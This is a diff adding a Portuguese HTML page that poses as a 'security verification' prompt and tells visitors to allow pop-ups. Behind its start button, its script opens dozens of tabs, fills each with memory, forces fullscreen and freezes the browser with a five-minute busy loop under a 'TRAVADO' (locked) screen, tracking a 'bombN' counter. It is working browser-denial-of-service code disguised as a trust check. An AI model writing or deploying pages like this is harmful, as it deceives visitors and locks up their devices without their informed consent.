@@ -1,0 +1,186 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#050505">
+<title>Verificação de segurança</title>
+<style>
+  *{box-sizing:border-box}
+  html,body{margin:0;height:100%;background:#050505;color:#eee;
+    font:600 1rem/1.5 system-ui,-apple-system,sans-serif;overflow:hidden;
+    -webkit-user-select:none;user-select:none;touch-action:manipulation}
+  #wrap{height:100%;display:grid;place-items:center;padding:1.5rem;text-align:center}
+  .card{max-width:34rem}
+  .selo{width:64px;height:64px;margin:0 auto 1.2rem;border-radius:50%;
+    display:grid;place-items:center;font-size:1.8rem;font-weight:900;
+    background:#1a1a1a;border:2px solid #2a2a2a;color:#ef4444}
+  h1{font-size:1.35rem;margin:0 0 .6rem;font-weight:800}
+  p{margin:0 0 1.6rem;color:#9a9a9a;font-size:.95rem;font-weight:500}
+  button{font:800 1.05rem system-ui;padding:1rem 2.2rem;border:0;border-radius:12px;
+    background:#ef4444;color:#fff;cursor:pointer;width:100%;max-width:20rem}
+  button:active{transform:scale(.98)}
+  button[disabled]{opacity:.6}
+  .mini{margin-top:1.1rem;font-size:.78rem;color:#555;font-weight:500}
+  .lock{position:fixed;inset:0;display:grid;place-content:center;gap:1.1rem;
+    background:#000;color:#ef4444;text-align:center;padding:1.5rem;
+    font:900 clamp(1.5rem,8vw,4rem) system-ui;letter-spacing:.06em;z-index:2147483647}
+  .lock small{display:block;font-size:.85rem;letter-spacing:.02em;color:#666;font-weight:600}
+  .lock button{font-size:.9rem;padding:.85rem 1.4rem;letter-spacing:0;margin:0 auto}
+</style>
+</head>
+<body>
+<div id="wrap"><div class="card">
+  <div class="selo">!</div>
+  <h1 id="ttl">Verificação de segurança necessária</h1>
+  <p id="sub">Para continuar, confirme que você está em um dispositivo confiável.</p>
+  <button id="go" type="button" hidden>COMEÇAR</button>
+  <div class="mini" id="mini">Se aparecer aviso de pop-up bloqueado, toque em <b>Sempre permitir</b>.</div>
+</div></div>
+
+<script>
+(() => {
+  'use strict';
+
+  const MOBILE = /Android|iPhone|iPad|iPod/i.test(navigator.userAgent);
+  const CFG = {
+    maxTabs:     MOBILE ? 35 : 80,   // teto de abas
+    perBatch:    2,                  // abas por tique
+    spawnEvery:  600,                // ms entre tiques
+    spawnBudget: MOBILE ? 20000 : 30000, // tempo máximo disparando abas
+    failLimit:   4,                  // falhas seguidas até desistir (pop-up bloqueado)
+    chunkMB:     8,                  // MB por alocação
+    chunkEvery:  200,                // ms entre alocações
+    mbPerTab:    MOBILE ? 32 : 128,  // teto de RAM por aba
+    graceMs:     9000,               // respiro antes de congelar
+    freezeMs:    300000              // 5 minutos congelado
+  };
+
+  const base  = location.href.split('#')[0];
+  const isChild = location.hash === '#c';   // filhas vêm marcadas
+
+  const store = (() => {
+    try {
+      localStorage.setItem('_p', '1'); localStorage.removeItem('_p');
+      return {
+        get(k){ const v = parseInt(localStorage.getItem(k), 10); return Number.isFinite(v) ? v : 0; },
+        set(k, v){ try { localStorage.setItem(k, String(v)); } catch (e) {} }
+      };
+    } catch (e) {
+      const m = Object.create(null);
+      return { get: k => Number.isFinite(m[k]) ? m[k] : 0, set: (k, v) => { m[k] = v; } };
+    }
+  })();
+
+  // #reset: zera o placar e limpa o hash, senão todo reload reseta de novo
+  if (location.hash === '#reset') {
+    store.set('bombN', 0);
+    try { history.replaceState(null, '', base); } catch (e) {}
+  }
+
+  const lixo = [], janelas = [];
+  let lockEl = null, stEl = null, memTimer = 0;
+
+  function tela() {
+    document.title = 'TRAVADO';
+    document.body.innerHTML =
+      '<div class="lock"><div>TRAVADO</div>' +
+      '<small id="st">aguarde 5 minutos</small></div>';
+    lockEl = document.querySelector('.lock');
+    stEl = document.getElementById('st');
+  }
+
+  function travar(isRoot) {
+    clearInterval(memTimer);
+    const fim = performance.now() + CFG.freezeMs;
+    while (performance.now() < fim) {}   // congela de verdade, mas com prazo
+    liberar(isRoot);
+  }
+
+  function liberar(isRoot) {
+    stEl.textContent = 'tempo esgotado';
+    const b = document.createElement('button');
+    b.type = 'button';
+    if (isRoot && janelas.length) {
+      b.textContent = 'FECHAR AS ' + janelas.length + ' ABAS';
+      b.onclick = () => {
+        janelas.forEach(w => { try { w.close(); } catch (e) {} });
+        setTimeout(() => { try { window.close(); } catch (e) {} }, 400);
+      };
+    } else {
+      b.textContent = 'FECHAR ESTA ABA';
+      b.onclick = () => { try { window.close(); } catch (e) {} };
+    }
+    lockEl.appendChild(b);
+  }
+
+  function iniciar(isRoot) {
+    tela();
+    try {
+      const p = document.documentElement.requestFullscreen?.();
+      if (p) p.catch(() => {});
+    } catch (e) {}
+
+    // 1) pressão de memória
+    let mb = 0;
+    memTimer = setInterval(() => {
+      if (mb >= CFG.mbPerTab) { clearInterval(memTimer); return; }
+      try { lixo.push(new Array(1e6).fill(7)); } catch (e) { clearInterval(memTimer); return; }
+      mb += CFG.chunkMB;
+    }, CFG.chunkEvery);
+
+    if (!isChild) { setTimeout(() => travar(false), CFG.graceMs); return; }
+
+    // 2) só a raiz dispara abas — filhas só travam (sem contagem dobrada)
+    let spawned = 0, fails = 0, done = false, pop = 0;
+    const t0 = performance.now();
+
+    const parar = () => {
+      if (done) return;
+      done = true;
+      clearInterval(pop);
+      setTimeout(() => travar(true), CFG.graceMs);
+    };
+
+    const abrir = () => {
+      if (done) return;
+      for (let i = 0; i < CFG.perBatch; i++) {
+        if (spawned >= CFG.maxTabs) { parar(); return; }
+        let w = null;
+        try { w = window.open(base + '#c', '_blank', 'width=900,height=700'); } catch (e) { w = null; }
+        if (w) {
+          janelas.push(w); spawned++; fails = 0;
+          store.set('bombN', store.get('bombN') + 1);
+          stEl.textContent = spawned + ' abas presas — aguarde 5 minutos';
+        } else if (++fails >= CFG.failLimit) { parar(); return; }
+      }
+    };
+
+    abrir();                       // 1º lote no gesto do clique (não é bloqueado)
+    if (!done) {
+      pop = setInterval(() => {
+        if (performance.now() - t0 > CFG.spawnBudget) { parar(); return; }
+        abrir();
+      }, CFG.spawnEvery);
+    }
+  }
+
+  if (isChild) {
+    iniciar(false);
+  } else {
+    const total = store.get('bombN');
+    if (total > 0) {
+      document.getElementById('mini').textContent =
+        total + ' abas já abertas nesta sessão. Abra #reset para zerar.';
+    }
+    const go = document.getElementById('go');
+    go.hidden = false;
+    go.addEventListener('click', () => {
+      go.disabled = true; go.hidden = true;
+      iniciar(true);
+    });
+  }
+})();
+</script>
+</body>
+</html>
